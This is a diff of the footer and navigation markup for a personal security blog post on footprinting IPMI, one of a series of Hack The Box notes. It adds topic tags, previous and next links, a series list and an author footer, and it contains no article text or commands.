-      <li><a href="oracle-tns.html">Footprinting Oracle TNS</a></li>
-      <li class="current">Footprinting IPMI &lt;- you are here</li>
-      <li><a href="windows-remote-management.html">Footprinting Windows Remote Management (RDP, WinRM, WMI)</a></li>
-      <li><a href="linux-remote-management.html">Footprinting Linux Remote Management (SSH, Rsync, R-Services)</a></li>
-    </ul>
-  </nav>
-
-  </main>
-
-  <script src="/post.js?v=f8c0f41403"></script>
+        </article>
+      <footer class="doc-foot">
+        <p class="doc-tags">Topics: <span>htb</span><span>footprinting</span><span>ipmi</span><span>bmc</span><span>ilo</span><span>idrac</span><span>hashcat</span><span>enumeration</span></p>
+        <nav class="pager" aria-label="Footprinting Services">
+          <a class="pager-prev" href="/oracle-tns.html" rel="prev"><small>← Previous</small><span>Footprinting Oracle TNS</span></a>
+          <a class="pager-next" href="/windows-remote-management.html" rel="next"><small>Next →</small><span>Footprinting Windows Remote Management (RDP, WinRM, WMI)</span></a>
+        </nav>
+        <details class="series-list">
+          <summary>All 12 posts in Footprinting Services</summary>
+          <ol>
+            <li><a href="/nfs.html">Footprinting NFS</a></li>
+            <li><a href="/ftp.html">Footprinting FTP</a></li>
+            <li><a href="/dns.html">Footprinting DNS</a></li>
+            <li><a href="/smtp.html">Footprinting SMTP</a></li>
+            <li><a href="/imap-pop3.html">Footprinting IMAP / POP3</a></li>
+            <li><a href="/snmp.html">Footprinting SNMP</a></li>
+            <li><a href="/mysql.html">Footprinting MySQL</a></li>
+            <li><a href="/mssql.html">Footprinting MSSQL</a></li>
+            <li><a href="/oracle-tns.html">Footprinting Oracle TNS</a></li>
+            <li><span aria-current="page">Footprinting IPMI</span></li>
+            <li><a href="/windows-remote-management.html">Footprinting Windows Remote Management (RDP, WinRM, WMI)</a></li>
+            <li><a href="/linux-remote-management.html">Footprinting Linux Remote Management (SSH, Rsync, R-Services)</a></li>
+          </ol>
+        </details>
+      </footer>
+      </div>
+    </main>
+  </div>
+  <footer class="site-footer">
+    <div class="site-footer-inner">
+      <div class="footer-id">
+        <strong>Aymane Elouafi</strong>
+        <p>Cybersecurity Engineer. Notes, write-ups and live projects on offensive and defensive security.</p>
+      </div>
+      <nav class="footer-links" aria-label="Elsewhere">
+        <a href="https://github.com/aymane-elouafi" target="_blank" rel="noopener">GitHub</a>
+        <a href="https://www.linkedin.com/in/aymane-elouafi" target="_blank" rel="noopener">LinkedIn</a>
+        <a href="https://profile.hackthebox.com/profile/019fc7ef-cecd-73b9-839f-3b4b881896dc" target="_blank" rel="noopener">Hack The Box</a>
+      </nav>
+      <p class="footer-fine">© 2026 Aymane Elouafi. Written in Markdown, built with a small Node script, synced from GitHub.</p>
+    </div>
+  </footer>
+  <script src="/post.js?v=62364b4f85"></script>
 </body>
 </html>
